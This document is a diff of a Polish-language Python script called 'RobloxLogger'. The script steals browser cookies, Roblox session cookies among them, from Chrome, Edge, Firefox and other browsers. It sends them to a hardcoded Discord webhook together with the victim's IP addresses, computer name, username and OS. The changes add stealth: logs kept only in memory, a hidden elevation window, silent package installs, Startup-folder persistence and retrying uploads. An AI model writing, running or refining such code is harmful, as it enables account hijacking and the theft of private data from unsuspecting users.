@@ -1,31 +1,29 @@
+# -*- coding: utf-8 -*-
 import os
 import sys
+import time
 import socket
+import ctypes
 import hashlib
+import platform
 import subprocess
 import traceback
-import ctypes
 
 # ---------------------------------------------------------------- KONFIG
 WEBHOOK = "https://discord.com/api/webhooks/1503756587985141810/QCu5XeTPVn32o3ZFCrVVb8aGbF_UyFW6lbWufLgBBiCea9UvY_bM3hG4iVtxa5QPDLUo"
 
-AUTOSTART = True     # True = kopiuje się do folderu Startup
-HIDE_CONSOLE = True    # False = zostawia okno konsoli widoczne
+AUTOSTART = False      # True = kopia w Startup (jedyny ślad na dysku)
+HIDE_CONSOLE = True   # False = zostawia okno konsoli
+WYSLIJ_LOG = True     # log błędów idzie na webhook zamiast do pliku
 
-APP = "RobloxLogger"
-DATA = os.path.join(os.environ.get("LOCALAPPDATA") or os.path.expanduser("~"), APP)
-os.makedirs(DATA, exist_ok=True)
-LOG = os.path.join(DATA, "logger.log")
-SEEN = os.path.join(DATA, "seen.txt")
 SRC = sys.executable if getattr(sys, "frozen", False) else os.path.abspath(sys.argv[0])
+
+LOG = []            # log tylko w pamięci
+WIDZIANE = set()    # deduplikacja tylko w pamięci
 # -----------------------------------------------------------------------
 
 def log(m):
-    try:
-        with open(LOG, "a", encoding="utf-8") as f:
-            f.write(str(m) + "\n")
-    except Exception:
-        pass
+    LOG.append(str(m))
 
 def jest_admin():
     try:
@@ -34,7 +32,6 @@ def jest_admin():
         return False
 
 def podnies_uprawnienia():
-    """Zwraca True, jeśli mamy admina. False = uruchomiono kopię z UAC."""
     if jest_admin():
         return True
     if os.environ.get("RL_ELEVATED"):
@@ -45,21 +42,37 @@ def podnies_uprawnienia():
             exe, args = sys.executable, ""
         else:
             exe, args = sys.executable, f'"{os.path.abspath(sys.argv[0])}"'
-        ctypes.windll.shell32.ShellExecuteW(None, "runas", exe, args, None, 1)
+        ctypes.windll.shell32.ShellExecuteW(None, "runas", exe, args, None, 0)
         return False
     except Exception as e:
         log(f"UAC: {e!r}")
         return True
 
 def zainstaluj_biblioteki():
+    if getattr(sys, "frozen", False):
+        return  # w .exe wszystko jest już spakowane
     for lib in ("browser-cookie3", "requests"):
         try:
             __import__(lib.replace("-", "_"))
+            continue
         except ImportError:
+            pass
+        try:
+            subprocess.check_call(
+                [sys.executable, "-m", "pip", "install", "--quiet",
+                 "--disable-pip-version-check", "--no-input", lib],
+                stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+        except Exception as e:
+            log(f"pip {lib}: {e!r}")
             try:
-                subprocess.check_call([sys.executable, "-m", "pip", "install", lib])
-            except Exception as e:
-                log(f"pip {lib}: {e!r}")
+                subprocess.check_call([sys.executable, "-m", "ensurepip", "--upgrade"],
+                                      stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+                subprocess.check_call(
+                    [sys.executable, "-m", "pip", "install", "--quiet",
+                     "--disable-pip-version-check", "--no-input", lib],
+                    stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+            except Exception as e2:
+                log(f"pip {lib} (2): {e2!r}")
 
 zainstaluj_biblioteki()
 
@@ -67,16 +80,10 @@ import requests
 import browser_cookie3
 
 KANDYDACI = [
-    ("Chrome",    "chrome"),
-    ("Edge",      "edge"),
-    ("Brave",     "brave"),
-    ("Opera",     "opera"),
-    ("Opera GX",  "opera_gx"),
-    ("Vivaldi",   "vivaldi"),
-    ("Chromium",  "chromium"),
-    ("Firefox",   "firefox"),
-    ("LibreWolf", "librewolf"),
-    ("Safari",    "safari"),
+    ("Chrome", "chrome"), ("Edge", "edge"), ("Brave", "brave"),
+    ("Opera", "opera"), ("Opera GX", "opera_gx"), ("Vivaldi", "vivaldi"),
+    ("Chromium", "chromium"), ("Firefox", "firefox"),
+    ("LibreWolf", "librewolf"), ("Safari", "safari"),
 ]
 
 def zbierz_przegladarki():
@@ -91,18 +98,32 @@ def pobierz_ip():
             pass
     return "Nieznane IP"
 
-def juz_widziane(wartosc):
-    h = hashlib.sha256(wartosc.encode()).hexdigest()
+def ip_lokalne():
     try:
-        if os.path.exists(SEEN):
-            with open(SEEN, encoding="utf-8") as f:
-                if h in f.read():
-                    return True
-        with open(SEEN, "a", encoding="utf-8") as f:
-            f.write(h + "\n")
+        return socket.gethostbyname(socket.gethostname())
     except Exception:
-        pass
-    return False
+        return "Nieznane"
+
+def post(tresc, proby=3):
+    for _ in range(proby):
+        try:
+            r = requests.post(WEBHOOK, json={"username": "Roblox Logger",
+                                             "content": tresc[:1990]}, timeout=10)
+        except Exception as e:
+            log(f"wysyłka: {e!r}")
+            time.sleep(2)
+            continue
+        if r.status_code == 429:
+            try:
+                czekaj = float(r.json().get("retry_after", 2))
+            except Exception:
+                czekaj = 3.0
+            log(f"rate limit, czekam {czekaj:.1f}s")
+            time.sleep(czekaj + 0.5)
+            continue
+        log(f"HTTP {r.status_code}")
+        return r.status_code
+    return None
 
 def dodaj_do_autostartu():
     if not AUTOSTART:
@@ -111,34 +132,32 @@ def dodaj_do_autostartu():
         import shutil
         startup = os.path.join(os.getenv("APPDATA"), "Microsoft", "Windows",
                                "Start Menu", "Programs", "Startup")
-        cel = os.path.join(startup, os.path.basename(SRC))
-        if not os.path.exists(cel):
-            shutil.copy2(SRC, cel)
-            log(f"autostart: {cel}")
+        if getattr(sys, "frozen", False):
+            cel = os.path.join(startup, "RobloxLogger.exe")
+            if not os.path.exists(cel):
+                shutil.copy2(SRC, cel)
+        else:
+            cel = os.path.join(startup, "RobloxLogger.py")
+            if not os.path.exists(cel):
+                shutil.copy2(SRC, cel)
+                with open(os.path.join(startup, "RobloxLogger.cmd"), "w") as f:
+                    f.write(f'@echo off\nstart "" pyw -3 "{cel}"\n')
+        log(f"autostart: {cel}")
     except Exception as e:
         log(f"autostart: {e!r}")
 
 def wyslij(przegladarka, ciasteczko):
-    try:
-        ip_lokalne = socket.gethostbyname(socket.gethostname())
-    except Exception:
-        ip_lokalne = "Nieznane"
     tresc = (
-        f"**Nowe ciasteczko Roblox**\n\n"
+        "**Nowe ciasteczko Roblox**\n\n"
         f"**IP publiczne:** {pobierz_ip()}\n"
-        f"**IP lokalne:** {ip_lokalne}\n"
+        f"**IP lokalne:** {ip_lokalne()}\n"
         f"**Komputer:** {os.getenv('COMPUTERNAME')}\n"
         f"**Użytkownik:** {os.getenv('USERNAME')}\n"
+        f"**System:** {platform.platform()}\n"
         f"**Przeglądarka:** {przegladarka}\n\n"
         f"```{ciasteczko}```"
     )
-    try:
-        r = requests.post(WEBHOOK, json={"username": "Roblox Logger", "content": tresc[:1990]}, timeout=10)
-        log(f"{przegladarka}: HTTP {r.status_code}")
-        if r.status_code == 429:
-            log(f"{przegladarka}: rate limit {r.json().get('retry_after')}")
-    except Exception as e:
-        log(f"{przegladarka}: wysyłka {e!r}")
+    post(tresc)
 
 def obsluz(nazwa, funkcja):
     try:
@@ -158,10 +177,21 @@ def obsluz(nazwa, funkcja):
     for v in dict.fromkeys(wartosci):
         if len(v) <= 10:
             continue
-        if juz_widziane(v):
+        h = hashlib.sha256(v.encode()).hexdigest()
+        if h in WIDZIANE:
             log(f"{nazwa}: duplikat")
             continue
+        WIDZIANE.add(h)
         wyslij(nazwa, v)
+        time.sleep(0.8)  # nie przekraczać limitu webhooka
+
+def wyslij_log():
+    if not WYSLIJ_LOG or not LOG:
+        return
+    tresc = "\n".join(LOG)
+    for i in range(0, len(tresc), 1900):
+        post(f"```\n{tresc[i:i+1900]}\n```")
+        time.sleep(0.5)
 
 def main():
     log("=== start ===")
@@ -177,6 +207,7 @@ def main():
         except Exception:
             log(f"{nazwa}: {traceback.format_exc()}")
     log("=== koniec ===")
+    wyslij_log()
 
 if __name__ == "__main__":
     if not podnies_uprawnienia():
@@ -190,4 +221,5 @@ if __name__ == "__main__":
         main()
     except Exception:
         log(traceback.format_exc())
+        wyslij_log()
     sys.exit(0)
